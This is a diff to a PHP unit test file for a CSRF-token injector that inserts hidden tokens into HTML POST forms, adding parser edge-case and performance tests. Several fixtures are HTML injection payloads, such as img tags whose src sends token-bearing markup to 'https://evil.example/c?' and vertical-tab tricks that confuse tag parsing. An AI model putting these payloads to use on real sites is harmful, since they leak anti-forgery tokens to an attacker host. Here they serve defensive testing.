@@ -47,6 +47,11 @@ class e_token_injectorTest extends \Test\Unit
 		$this->assertStringNotContainsString('name="e-token"', $this->inject($html));
 	}
 
+	private function assertTokenCount($expected, $out)
+	{
+		$this->assertSame($expected, substr_count($out, 'name="e-token"'));
+	}
+
 	public function testPostFormGetsTheToken()
 	{
 		$this->assertInjected('<form method="post" action="/admin.php"><input name="a" /></form>');
@@ -83,6 +88,13 @@ class e_token_injectorTest extends \Test\Unit
 			$this->assertNotInjected('<form method="post" action="MAILTO:someone@evil.example"><input name="a" /></form>');
 			$this->assertNotInjected('<form method="post" ACTION="https://evil.example/collect"><input name="a" /></form>');
 			$this->assertNotInjected('<SCRIPT>var t = \'<form method="post" action="/x">\';</SCRIPT>');
+			$this->assertNotInjected('<TITLE><form method="post" action="/x"></title>');
+			$this->assertNotInjected('<IFRAME><form method="post" action="/x"></IFRAME>');
+			$this->assertNotInjected('<NOSCRIPT><form method="post" action="/x"></NOSCRIPT>');
+			$this->assertNotInjected('<PLAINTEXT><form method="post" action="/x">a');
+			$this->assertNotInjected('<SCRIPT><!--<SCRIPT></SCRIPT><form method="post" action="/x"></SCRIPT>');
+			$this->assertInjected('<SCRIPT>var t = 1;</script><form method="post" action="/x">a</form>');
+			$this->assertInjected('<TITLE>t</TITLE><IFRAME></IFRAME><NOSCRIPT></NOSCRIPT><SCRIPT><!--<SCRIPT></SCRIPT>--></SCRIPT><form method="post" action="/x">a</form>');
 		}
 		finally
 		{
@@ -122,7 +134,7 @@ class e_token_injectorTest extends \Test\Unit
 	{
 		$out = $this->inject('<textarea><form method="post">a</form></textarea><form method="post">b</form>');
 
-		$this->assertSame(1, substr_count($out, 'name="e-token"'));
+		$this->assertTokenCount(1, $out);
 		$this->assertStringContainsString('<textarea><form method="post">a</form></textarea>', $out);
 	}
 
@@ -204,9 +216,8 @@ class e_token_injectorTest extends \Test\Unit
 
 	public function testAGreaterThanInsideAnAttributeDoesNotSplitTheTag()
 	{
-		$out = $this->inject('<form method="post" action="/x" title="a>b">y</form>');
-
-		$this->assertStringContainsString('title="a>b"><input type="hidden" name="e-token"', $out);
+		$this->assertStringContainsString('title="a>b"><input type="hidden" name="e-token"', $this->inject('<form method="post" action="/x" title="a>b">y</form>'));
+		$this->assertStringContainsString("title='a>b'><input type=\"hidden\" name=\"e-token\"", $this->inject("<form method=\"post\" action=\"/x\" title='a>b'>y</form>"));
 	}
 
 	public function testTokenIsPublishedInTheDocumentHead()
@@ -351,6 +362,7 @@ class e_token_injectorTest extends \Test\Unit
 		$html = '<!-- x --!><form method="post" action="/x">a</form><!-- y -->';
 
 		$this->assertInjected($html);
+		$this->assertNotInjected('<!-- x><img alt=\' --!><img alt=\'>\' src=\'https://evil.example/c?<form method=post action=/x>\'>');
 	}
 
 	/**
@@ -390,6 +402,265 @@ class e_token_injectorTest extends \Test\Unit
 			. str_repeat('<p><span>t</span></p>', 200)
 			. '<form method="post" action="/b">2</form>';
 
-		$this->assertSame(2, substr_count($this->inject($html), 'name="e-token"'));
+		$this->assertTokenCount(2, $this->inject($html));
+	}
+
+	/**
+	 * Openers a page never closes are read once, not once for every opener before them.
+	 *
+	 * @dataProvider openersThePageNeverCloses
+	 * @param string $openers
+	 */
+	public function testAPageOfOpenersTakesAboutAsLongAsAPageOfTags($openers)
+	{
+		$page = function ($body)
+		{
+			return '<form method="post" action="/a">' . $body . '<form method="post" action="/b"></form>';
+		};
+
+		$took = self::leastProcessorTimes(function ($html)
+		{
+			$this->inject($html);
+		}, array('openers' => $page($openers), 'tags' => $page(str_repeat('<b>x</b>', (int) (strlen($openers) / 8)))));
+
+		self::assertLessThan(4, $took['openers'] / $took['tags'], json_encode($took));
+		$this->assertStringContainsString('action="/a"><input type="hidden" name="e-token"', $this->inject($page($openers)));
+	}
+
+	public function openersThePageNeverCloses()
+	{
+		return array(
+			'textareas' => array(str_repeat('<textarea>', 16000)),
+			'scripts' => array(str_repeat('<script>', 16000)),
+			'comments' => array(str_repeat('<!-- x>', 16000)),
+			'tags after a stray quote' => array(str_repeat('<b ">"', 16000) . '"'),
+			'textareas closed once by an end tag with an attribute' => array(str_repeat('<textarea>', 16000) . '</textarea x>'),
+			'noscripts' => array(str_repeat('<noscript>', 16000)),
+			'scripts with escaped text' => array(str_repeat('<script><!--<script>', 8000)),
+			'scripts closed once by an end tag with an attribute' => array(str_repeat('<script>', 16000) . '</script x>'),
+			'nested script start tags in escaped text' => array('<script>' . str_repeat('<!--<script>', 8000) . '-->'),
+		);
+	}
+
+	/**
+	 * A browser reads all that follows a textarea the page never closes as the textarea's text.
+	 */
+	public function testAFormAfterATextareaThePageNeverClosesIsLeftAlone()
+	{
+		$this->assertNotInjected('<textarea name="t"><form method="post" action="/x">a</form>');
+	}
+
+	public function testAFormTagThePageNeverClosesIsLeftAlone()
+	{
+		$this->assertNotInjected('<form method="post" action="/x" title="a>b');
+		$this->assertNotInjected("<form method=\"post\" action=\"/x\" title='a>b");
+	}
+
+	public function testAQuoteThatDoesNotFollowAnEqualsSignOpensNoValue()
+	{
+		$this->assertInjected('<b ">"<form method="post" action="/x">a</form>');
+	}
+
+	public function testAnEmptyCommentEndsWhereABrowserEndsIt()
+	{
+		$this->assertInjected('<!--><form method="post" action="/x">a</form><!-- footer -->');
+		$this->assertInjected('<!---><form method="post" action="/x">a</form><!-- footer -->');
+	}
+
+	public function testAScriptOpenerInsideABogusCommentDoesNotSwallowLaterForms()
+	{
+		$this->assertInjected('<!x<script>><form method="post" action="/x">a</form><script>var a = 1;</script>');
+		$this->assertInjected('<?x<script>><form method="post" action="/x">a</form><script>var a = 1;</script>');
+		$this->assertInjected('</ x<script>><form method="post" action="/x">a</form><script>var a = 1;</script>');
+	}
+
+	public function testATagWhoseNameOnlyBeginsWithFormIsNoForm()
+	{
+		$out = $this->inject("<form-x method=\"post\"><formula method=\"post\"><form\v method=\"post\"><form method=\"post\" action=\"/x\">a</form>");
+
+		$this->assertTokenCount(1, $out);
+		$this->assertStringContainsString('<form method="post" action="/x"><input type="hidden" name="e-token"', $out);
+	}
+
+	/**
+	 * @dataProvider equalsSignsThatOpenNoValue
+	 * @param string $tag
+	 */
+	public function testAQuoteOpensAValueOnlyAfterAnAttributeNameAndItsEqualsSign($tag)
+	{
+		$this->assertNotInjected($tag . '<textarea name="t">"<form method="post" action="/x"></textarea>');
+	}
+
+	public function equalsSignsThatOpenNoValue()
+	{
+		return array(
+			'vertical tab after the equals sign' => array("<b x=\v\">"),
+			'second equals sign' => array('<b x==">'),
+			'name that starts with an equals sign' => array('<p =">'),
+			'equals sign in the tag name' => array('<a=">'),
+			'equals sign straight after a quoted value' => array('<a b="c"=">'),
+			'equals sign inside an unquoted value' => array('<a href=/x?a="b>'),
+		);
+	}
+
+	/**
+	 * @dataProvider tagsWithAVerticalTab
+	 * @param string $tag
+	 */
+	public function testAVerticalTabInATagIsNoWhitespace($tag)
+	{
+		$this->assertNotInjected($tag);
+	}
+
+	public function tagsWithAVerticalTab()
+	{
+		return array(
+			'in the tag name' => array("<b\v='x t='><img src='><iframe srcdoc='></iframe>&lt;img src=&#39;https://evil.example/c?<form method=post action=/x>&#39;&gt;'>"),
+			'as an attribute name before an equals sign' => array("<img \v='>' src='https://evil.example/c?<form method=post action=/x>'>"),
+			'as an attribute name' => array("<img \v src='https://evil.example/c?<form method=post action=/x>'>"),
+			'at the start of an unquoted value' => array("<iframe x=\v=' srcdoc='></iframe>&lt;img src=&#39;https://evil.example/c?<form method=post action=/x>&#39;&gt;'></iframe>"),
+			'inside an unquoted value' => array("<iframe alt=x\v=' srcdoc='></iframe>&lt;img src=&#39;https://evil.example/c?<form method=post action=/x>&#39;&gt;'></iframe>"),
+		);
+	}
+
+	/**
+	 * @dataProvider valuesWithWhitespaceAroundTheEqualsSign
+	 * @param string $tag
+	 */
+	public function testWhitespaceAroundAnEqualsSignStillOpensAValue($tag)
+	{
+		$this->assertNotInjected($tag);
+	}
+
+	public function valuesWithWhitespaceAroundTheEqualsSign()
+	{
+		return array(
+			'space after it' => array('<img src= \'https://evil.example/c?x><form method="post" action="/x">\'>'),
+			'space before it' => array('<img src =\'https://evil.example/c?x><form method="post" action="/x">\'>'),
+			'line breaks on both sides' => array("<img src\n=\n'https://evil.example/c?x><form method=\"post\" action=\"/x\">'>"),
+		);
+	}
+
+	/**
+	 * @dataProvider elementsWhoseTextIsNeverMarkup
+	 * @param string $html
+	 */
+	public function testAFormInTheTextOfARawTextElementIsLeftAlone($html)
+	{
+		$this->assertNotInjected($html);
+	}
+
+	public function elementsWhoseTextIsNeverMarkup()
+	{
+		return array(
+			'title' => array('<title><form method="post" action="/x"></title>'),
+			'style' => array('<style>a{background:url(\'/x?<form method="post" action="/x">\')}</style>'),
+			'xmp' => array('<xmp><form method="post" action="/x"></xmp>'),
+			'iframe' => array('<iframe><form method="post" action="/x"></iframe>'),
+			'noembed' => array('<noembed><form method="post" action="/x"></noembed>'),
+			'noframes' => array('<noframes><form method="post" action="/x"></noframes>'),
+			'plaintext' => array('<plaintext></plaintext><form method="post" action="/x">'),
+			'noscript' => array('<noscript><form method="post" action="/x"></noscript>'),
+			'textarea, past an end tag whose name only begins with its own' => array('<textarea></textarea-x><form method="post" action="/x"></textarea>'),
+			'title, past an end tag whose name only begins with its own' => array('<title></title-x><form method="post" action="/x"></title>'),
+			'iframe, past an end tag whose name only begins with its own' => array('<iframe></iframe-x><form method="post" action="/x"></iframe>'),
+			'noscript, past an end tag whose name only begins with its own' => array('<noscript></noscript-x><form method="post" action="/x"></noscript>'),
+			'script, past an end tag whose name only begins with its own' => array('<script></script-x><form method="post" action="/x"></script>'),
+			'textarea, past the end tag of another such element' => array('<textarea></style><b title=\'</textarea><img alt=\'>\' src=\'https://evil.example/c?<form method=post action=/x>\'>'),
+			'title, past the end tag of noscript' => array('<title></noscript><b title=\'</title><img alt=\'>\' src=\'https://evil.example/c?<form method=post action=/x>\'>'),
+			'textarea, past an end tag followed by a vertical tab' => array("<textarea></textarea\v><b title='</textarea><img alt='>' src='https://evil.example/c?<form method=post action=/x>'>"),
+			'script, after a start tag followed by a vertical tab' => array("<script\v><img src='https://evil.example/c?</script><form method=post action=/x>'>"),
+			'script, past an end tag followed by a vertical tab' => array("<script></script\v><b title='</script><img alt='>' src='https://evil.example/c?<form method=post action=/x>'>"),
+		);
+	}
+
+	/**
+	 * @dataProvider namesThatOnlyBeginWithARawTextName
+	 * @param string $tag
+	 */
+	public function testATagWhoseNameOnlyBeginsWithARawTextNameOpensNothing($tag)
+	{
+		$this->assertInjected($tag . '<form method="post" action="/x">a</form>');
+	}
+
+	public function namesThatOnlyBeginWithARawTextName()
+	{
+		return array(
+			'textarea' => array('<textarea-x>'),
+			'textarea followed by a vertical tab' => array("<textarea\v>"),
+			'script' => array('<script-x>'),
+			'title' => array('<title-bar>'),
+			'style' => array('<style-x>'),
+			'xmp' => array('<xmp-x>'),
+			'iframe' => array('<iframe-x>'),
+			'noembed' => array('<noembed-x>'),
+			'noframes' => array('<noframes-x>'),
+			'noscript' => array('<noscript-x>'),
+			'plaintext' => array('<plaintext-x>'),
+			'plaintext followed by a vertical tab' => array("<plaintext\v>"),
+		);
+	}
+
+	/**
+	 * A browser with scripting on reads noscript as text, so an end tag inside it opens no attribute value.
+	 */
+	public function testNoscriptIsReadAsABrowserWithScriptingOnReadsIt()
+	{
+		$this->assertNotInjected('<noscript></p title=\'</noscript><img src=\'https://evil.example/c?x><form method=post action=/x>\'>');
+		$this->assertInjected('<noscript></p title="</noscript><form method="post" action="/x">a</form>">');
+		$this->assertInjected('<noscript><textarea></noscript><form method="post" action="/x">a</form>');
+	}
+
+	/**
+	 * @dataProvider scriptsWithEscapedText
+	 * @param string $html
+	 * @param bool   $tokenised
+	 */
+	public function testAScriptsEscapedTextEndsWhereABrowserEndsIt($html, $tokenised)
+	{
+		$this->assertTokenCount($tokenised ? 1 : 0, $this->inject($html));
+	}
+
+	public function scriptsWithEscapedText()
+	{
+		return array(
+			'nested script start tag' => array('<script><!--<script></script><form method="post" action="/x"></script>', false),
+			'end tag with a quote after a nested script' => array('<script><!--<script></script></p title=\'</script><img src=\'https://evil.example/c?x><form method=post action=/x>\'>', false),
+			'document.write of a script' => array('<script><!-- document.write(\'<script src="a.js"></script>\'); //--></script><form method="post" action="/x">a</form>', true),
+			'end tag in escaped text' => array('<script><!--</script><form method="post" action="/x">a</form>', true),
+			'escaped text closed' => array('<script><!-- a --></script><form method="post" action="/x">a</form>', true),
+			'escaped text closed at once' => array('<script><!--><script></script><form method="post" action="/x">a</form>', true),
+			'escaped text closed at once by a dash' => array('<script><!---><script></script><form method="post" action="/x">a</form>', true),
+			'escaped text closed inside a nested script start tag' => array('<script><!--<script>--></script><form method="post" action="/x">a</form><script></script>', true),
+			'nested script start tag after escaped text closed' => array('<script><!-- --><script></script><img src=\'https://evil.example/c?</script><form method=post action=/x>\'>', false),
+			'tag whose name only begins with script in escaped text' => array('<script><!--<scriptx></script><img src=\'https://evil.example/c?</script><form method=post action=/x>\'>', false),
+			'nested script start tag followed by a vertical tab' => array("<script><!--<script\v></script><img src='https://evil.example/c?</script><form method=post action=/x>'>", false),
+			'script start tag followed by a vertical tab before a nested one' => array("<script><!--<script\v><script></script><b title='</script><img alt='>' src='https://evil.example/c?<form method=post action=/x>'>", false),
+			'end tag followed by a vertical tab in double-escaped text' => array("<script><!--<script></script\v></script><b title='</script><img alt='>' src='https://evil.example/c?<form method=post action=/x>'>", false),
+		);
+	}
+
+	/**
+	 * @dataProvider markupThatClosesWhatItOpens
+	 * @param string $html
+	 */
+	public function testMarkupThatClosesWhatItOpensDoesNotSwallowLaterForms($html)
+	{
+		$this->assertInjected($html . '<form method="post" action="/x">a</form>');
+	}
+
+	public function markupThatClosesWhatItOpens()
+	{
+		return array(
+			'opener inside a title' => array('<title>Use <textarea> for input</title>'),
+			'comment opener inside a style' => array('<style>/* <!-- */</style>'),
+			'end tag carrying a comment opener' => array('</p title="<!--">'),
+			'end tag carrying a script opener' => array('</p title="<script>">'),
+			'textarea end tag with a slash' => array('<textarea name="t"></textarea/>'),
+			'textarea end tag with an attribute' => array('<textarea name="t"></textarea foo>'),
+			'script end tag with a slash' => array('<script></script/>'),
+			'textarea opener carrying its own end tag in a value' => array('<textarea title="a>b</textarea>c"></textarea>'),
+			'many equals signs in one tag' => array('<a href=' . str_repeat('=', 200000) . '>l</a>'),
+		);
 	}
 }
